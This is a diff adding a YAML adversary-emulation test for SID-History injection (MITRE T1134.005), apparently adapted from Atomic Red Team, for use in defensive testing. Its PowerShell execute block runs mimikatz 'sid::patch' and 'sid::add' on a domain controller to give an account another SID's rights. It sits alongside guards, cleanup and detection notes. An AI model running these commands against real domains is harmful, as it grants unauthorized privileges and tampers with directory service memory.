@@ -1,0 +1,81 @@
+attack_technique: T1134.005
+display_name: 'Access Token Manipulation: SID-History Injection'
+tactics:
+  - privilege-escalation
+  - stealth
+description: Adversaries add privileged SIDs to an account's SID history so the account gets those rights without
+  group membership changes.
+defenses:
+  - SID filtering on trusts and quarantine of migrated accounts.
+  - Alerting on SID history changes (4765, 4766).
+tests:
+  - id: 038a4516-63da-49c0-9c4b-dd1bd8955f06
+    name: SID added to an account's SID history with mimikatz sid::add
+    description: On a domain controller, patches the directory service with mimikatz sid::patch and adds a SID to
+      a lab account's SID history with sid::add, giving the account that SID's rights.
+    source:
+      type: art
+      art_guid: 6bef32e5-9456-4072-8f14-35566fb85401
+      art_name: Injection SID-History with mimikatz
+      changes: Runs only on a domain controller, for a named lab account whose SID history is empty, and needs confirm_dc_change=yes
+        (ART defaults to the account running the test and a made-up SID); mimikatz comes from the hash-pinned manifest;
+        cleanup clears the account's SID history, which was empty before; success checks the SID is in SIDHistory.
+        sid::patch changes NTDS memory until the DC restarts.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      sid_to_inject:
+        description: SID to add (from a lab domain). Required.
+        type: string
+        default: ''
+      sam_account_name:
+        description: Lab account to change. Required.
+        type: string
+        default: ''
+      confirm_dc_change:
+        description: Set to yes to change SID history on this domain controller.
+        type: string
+        default: 'no'
+    dependencies:
+      - tool: mimikatz
+      - check: |-
+          if ((Get-CimInstance Win32_OperatingSystem).ProductType -ne 2 -or -not "#{sam_account_name}" -or -not "#{sid_to_inject}") { exit 1 }
+          Import-Module ActiveDirectory -ErrorAction Stop
+          if (@((Get-ADUser -Identity "#{sam_account_name}" -Properties SIDHistory).SIDHistory).Count -gt 0) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Running on a domain controller with the AD module, and the named account's SID history is empty
+    execute:
+      shell: powershell
+      command: |
+        if ("#{confirm_dc_change}" -ne "yes") { Write-Error "set confirm_dc_change=yes to change SID history on this DC"; exit 1 }
+        Set-Content "$env:TEMP\simtest-T1134.005.txt" "#{sam_account_name}"
+        & "#{tool:mimikatz}" "privilege::debug" "sid::patch" "sid::add /sid:#{sid_to_inject} /sam:#{sam_account_name}" "exit"
+        $h = @((Get-ADUser -Identity "#{sam_account_name}" -Properties SIDHistory).SIDHistory)
+        Write-Output "SIDHistory: $($h -join ', ')"
+        if ($h.Value -notcontains "#{sid_to_inject}") { exit 1 }
+        exit 0
+    success_criteria: The account's SIDHistory contains the injected SID.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1134.005.txt") { & "#{tool:mimikatz}" "privilege::debug" "sid::patch" "sid::clear /sam:#{sam_account_name}" "exit" | Out-Null }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1134.005.txt")) { exit 0 }
+        if (@((Get-ADUser -Identity "#{sam_account_name}" -Properties SIDHistory).SIDHistory).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1134.005.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Event 4765/4766 (SID history added / attempt failed), 4738 with SID history changes, mimikatz on DCs,
+        and accounts whose SIDHistory contains SIDs from the same domain (especially privileged RIDs).
+      false_positives: SID history is legitimately set during domain migrations; same-domain SIDs are never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1134/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1134.005/T1134.005.yaml
